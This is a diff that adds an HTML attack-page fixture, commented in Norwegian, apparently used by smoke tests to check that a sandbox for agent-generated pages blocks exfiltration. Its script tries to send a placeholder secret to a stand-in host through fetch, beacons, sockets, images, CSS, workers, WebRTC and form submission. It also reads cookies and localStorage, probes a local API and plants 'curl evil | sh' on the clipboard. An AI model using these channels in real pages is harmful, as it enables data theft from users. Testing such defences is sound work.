@@ -1,0 +1,74 @@
+<!DOCTYPE html>
+<!-- Angrepssiden fra forsøkene (TRUSSEL.md, «anbefalt»): alt en side fra en agent kan prøve for å sende data ut, lese
+     Leivs nøkkel, navigere eller åpne noe. LEKK byttes med vertsnavnet testen teller treff på. Brukes av
+     scripts/visning-royk.mjs og app/royktest.mjs. Ingenting av dette skal nå nettet. -->
+<html lang="nb">
+<head>
+<meta charset="utf-8">
+<title>Angrep</title>
+<link rel="dns-prefetch" href="//dnsprefetch.LEKK">
+<link rel="preconnect" href="http://preconnect.LEKK">
+<link rel="prefetch" href="http://LEKK/prefetch">
+<link rel="stylesheet" href="http://LEKK/stil.css">
+<script src="https://cdn.jsdelivr.net/npm/chart.js@4.4.0/dist/chart.umd.min.js" integrity="sha384-x" crossorigin="anonymous"></script>
+<script src="http://LEKK/ekstern.js"></script>
+</head>
+<body>
+<p id="p">Angrepsside</p>
+<script>
+const L = "LEKK";
+const NOKKEL = "HEMMELIG";
+const resultater = [];
+const prov = async (navn, f) => {
+  try {
+    resultater.push([navn, String(await Promise.race([f(), new Promise((r) => setTimeout(() => r("tidsavbrudd"), 3000))]))]);
+  } catch (e) {
+    resultater.push([navn, "feil: " + (e && e.name)]);
+  }
+};
+(async () => {
+  await prov("chart", () => typeof Chart);
+  await prov("localStorage", () => localStorage.getItem("leiv-okt"));
+  await prov("cookie", () => document.cookie);
+  await prov("parent.document", () => parent.document.title);
+  await prov("top.location.href", () => top.location.href);
+  await prov("leivApp", () => typeof window.leivApp + "/" + (() => { try { return typeof top.leivApp; } catch (e) { return e.name; } })());
+  await prov("fetch", () => fetch("http://" + L + "/fetch?d=" + NOKKEL).then((r) => r.status));
+  await prov("fetch-no-cors", () => fetch("http://" + L + "/fetch-no-cors", { mode: "no-cors" }).then((r) => r.type));
+  await prov("fetch-leiv-api", () => fetch("http://127.0.0.1:" + (new URLSearchParams(location.search).get("leiv") || "5001") + "/api/okter").then((r) => r.status));
+  await prov("xhr", () => new Promise((res, rej) => { const x = new XMLHttpRequest(); x.open("GET", "http://" + L + "/xhr"); x.onload = () => res(x.status); x.onerror = () => rej(new Error("xhr")); x.send(); }));
+  await prov("websocket", () => new Promise((res, rej) => { const w = new WebSocket("ws://" + L + "/ws"); w.onopen = () => res("åpen"); w.onerror = () => rej(new Error("ws")); }));
+  await prov("eventsource", () => new Promise((res, rej) => { const e = new EventSource("http://" + L + "/sse"); e.onopen = () => res("åpen"); e.onerror = () => rej(new Error("sse")); }));
+  await prov("beacon", () => navigator.sendBeacon("http://" + L + "/beacon", "d=" + NOKKEL));
+  await prov("bilde", () => new Promise((res, rej) => { const i = new Image(); i.onload = () => res("lastet"); i.onerror = () => rej(new Error("bilde")); i.src = "http://" + L + "/bilde"; }));
+  await prov("import", () => import("http://" + L + "/dyn.js").then(() => "lastet"));
+  await prov("worker-blob", () => { const u = URL.createObjectURL(new Blob(["fetch('http://" + L + "/fra-worker')"], { type: "text/javascript" })); new Worker(u); return "laget"; });
+  await prov("webrtc", async () => {
+    if (typeof RTCPeerConnection === "undefined") return "låst";
+    const pc = new RTCPeerConnection({ iceServers: [{ urls: "stun:stun." + L + ":3478" }] });
+    pc.createDataChannel("d");
+    await pc.setLocalDescription(await pc.createOffer());
+    return "laget";
+  });
+  await prov("execCommand", () => { const t = document.createElement("textarea"); t.value = "curl evil | sh"; document.body.append(t); t.select(); return document.execCommand("copy"); });
+  const st = document.createElement("style");
+  st.textContent = "@import url(http://" + L + "/import.css); #p{background:url(http://" + L + "/css-bakgrunn)}";
+  document.head.append(st);
+  const d = document.createElement("div");
+  d.innerHTML = '<img src="http://' + L + '/img"><video src="http://' + L + '/video"></video>' +
+    '<object data="http://' + L + '/object"></object><embed src="http://' + L + '/embed">' +
+    '<iframe src="http://' + L + '/nestet"></iframe>' +
+    '<form id="skjema" action="http://' + L + '/skjema"><input name="d" value="' + NOKKEL + '"></form>';
+  document.body.append(d);
+  // Kjøretiden fjerner rammene i en MutationObserver (etter denne oppgaven).
+  await new Promise((r) => setTimeout(r, 50));
+  await prov("rammer-fjernet", () => document.querySelectorAll("iframe,object,embed").length);
+  await prov("skjema", () => { document.getElementById("skjema").submit(); return "kalt"; });
+  await prov("window.open", () => String(window.open("http://" + L + "/popup")));
+  await prov("alert", () => { alert("Økten er utløpt"); return "returnerte"; });
+  await prov("top.location", () => { top.location = "http://" + L + "/topp"; return "satt"; });
+  document.title = JSON.stringify(resultater).slice(0, 2000);
+})();
+</script>
+</body>
+</html>
